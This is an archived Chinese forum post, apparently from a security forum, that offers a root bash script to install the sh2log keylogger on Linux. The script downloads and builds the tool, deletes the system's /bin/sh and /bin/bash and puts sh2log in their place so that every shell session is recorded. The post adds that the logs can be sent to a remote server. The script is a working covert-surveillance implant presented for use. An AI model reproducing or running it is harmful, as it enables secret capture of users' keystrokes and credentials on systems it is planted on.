@@ -1,0 +1,161 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>自动安装sh2log键盘记录的脚本</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>自动安装sh2log键盘记录的脚本</h1>
+
+<div class="meta">
+
+作者：litdgs
+
+<br>
+
+发布时间：2013-09-24 17:44:46
+
+<br>
+
+浏览：5916
+
+&nbsp;&nbsp;
+
+评论：15
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">自动安装sh2log键盘记录的脚本</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-09-24 17:44:46</span>
+<span class="meta_comments"><a href="articles-24381.html#comments">15</a></span>
+                        <span class="meta_author"><a href="members-profile-6021.html" title="litdgs" rel="author" class="article-meta-data"><i class="fa fa-user"></i>litdgs</a></span>
+                        <span class="meta_eyes">5916</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+关于sh2log参考 <a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Ffuzzexp.org%2Flinuxsh2log_keylogger.html" target="_blank">http://fuzzexp.org/linuxsh2log_keylogger.html</a><br>
+其实sh2log是可以设置成发送到远端的服务器，实时监控键盘记录。具体可以参考源码中readme：<div id="code0"><pre><code>#!/bin/bash<br>
+##<br>
+#from tools.net<br>
+#run the script as root<br>
+echo "installing sh2log "<br>
+dlurl='http://packetstorm.foofus.com/UNIX/loggers/sh2log-1.0.tgz'<br>
+echo "Fetching from"$dlurl<br>
+wget $dlurl<br>
+tar zxf sh2log-1.0.tgz<br>
+cd sh2log-1.0<br>
+DIS=`head /etc/issue -n 1|awk '{print $1}'`<br>
+if [ $DIS = "CentOS" ];then<br>
+yum install -y libX11-devel<br>
+elif [ $DIS = "Ubuntu" ] ; then<br>
+apt-get install libx11-dev<br>
+fi<br>
+make linux<br>
+mkdir /bin/shells/<br>
+cp -p /bin/sh /bin/shells/<br>
+cp -p /bin/bash /bin/shells/<br>
+rm -rf /bin/sh /bin/bash<br>
+cp -p sh2log /bin/sh<br>
+cp -p sh2log /bin/bash<br>
+./sh2logd</code></pre></div>会自动安装缺失的依赖包。在ubuntu10.04测试通过。理论上centos 也是ok的其他的发行版没有测试。应为sh2log跟内核无关，应该通用性还比较好 。<br>
+自动化才是方向。</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Wireless-articles.html">手机无线</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6021.html"><span>litdgs</span></a><span class="posts">6篇文章</span><span class="posts">181篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
